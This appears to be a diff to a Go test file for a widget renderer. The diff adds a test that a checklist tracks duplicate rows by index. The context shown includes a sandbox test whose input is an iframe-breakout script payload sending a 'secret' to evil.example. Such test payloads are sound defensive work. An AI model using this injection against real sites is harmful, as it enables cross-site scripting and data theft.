@@ -21,6 +21,14 @@ func TestRenderWidgetsAndCSP(t *testing.T) {
 	}
 }
 
+func TestChecklistTracksDuplicateTasksById(t *testing.T) {
+	doc := html.UnescapeString(RenderWidget("magic-checklist",
+		`{"items":[{"text":"Review","checked":false},{"text":"Review","checked":false}]}`, false, ""))
+	if !strings.Contains(doc, "ticked.includes(idx)") || strings.Contains(doc, ".map(it => it.text)") {
+		t.Fatalf("checklist still tracks rows by text:\n%s", doc)
+	}
+}
+
 func TestWidgetStaysInSandbox(t *testing.T) {
 	const fragment = `"></iframe><script>location = "https://evil.example/?d=secret"</script>`
 	doc := RenderWidget("magic-widget", fragment, false, "")
